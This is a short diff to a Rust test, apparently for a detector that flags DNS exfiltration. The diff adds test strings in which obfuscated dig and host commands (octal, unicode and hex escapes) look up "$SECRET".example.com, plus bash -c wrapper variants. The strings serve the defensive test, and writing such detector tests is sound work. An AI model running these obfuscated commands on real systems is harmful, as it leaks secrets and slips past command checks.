@@ -28,6 +28,8 @@ fn dns_exfil_flags_interpolated_query_names() {
         r#"d$'\151'g "$SECRET".example.com"#,
         r#"h$'\u006f'st "$SECRET".example.com"#,
         r#"h$'\U0000006f'st "$SECRET".example.com"#,
+        r#"h$'\x6f'st "$SECRET".example.com # don't run this"#,
+        r#"h$'\x6f'st "$SECRET".example.com 'unclosed"#,
         r#"bash -c 'host "$name".example.com'"#,
         r#""${runner:-bash}" -c 'host "$name".example.com'"#,
         r#"Don't run host "$name".example.com"#,
